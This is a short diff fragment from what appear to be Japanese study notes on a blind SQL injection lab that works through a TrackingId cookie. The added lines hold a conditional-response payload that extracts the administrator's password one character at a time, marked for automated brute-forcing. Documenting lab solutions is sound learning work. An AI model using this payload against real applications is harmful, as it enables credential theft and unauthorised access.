@@ -410,4 +410,10 @@ Cookieの中に```TrackingId```という独自のフィールドがあり、
 ```
 ![[assets/sqli-Exploiting blind SQL injection by triggering conditional responses-lab.png.png]]
 
+```
+'AND (select substring(password,1,1) from users WHERE username='administrator')='§b§
+```
 
+
+
+9
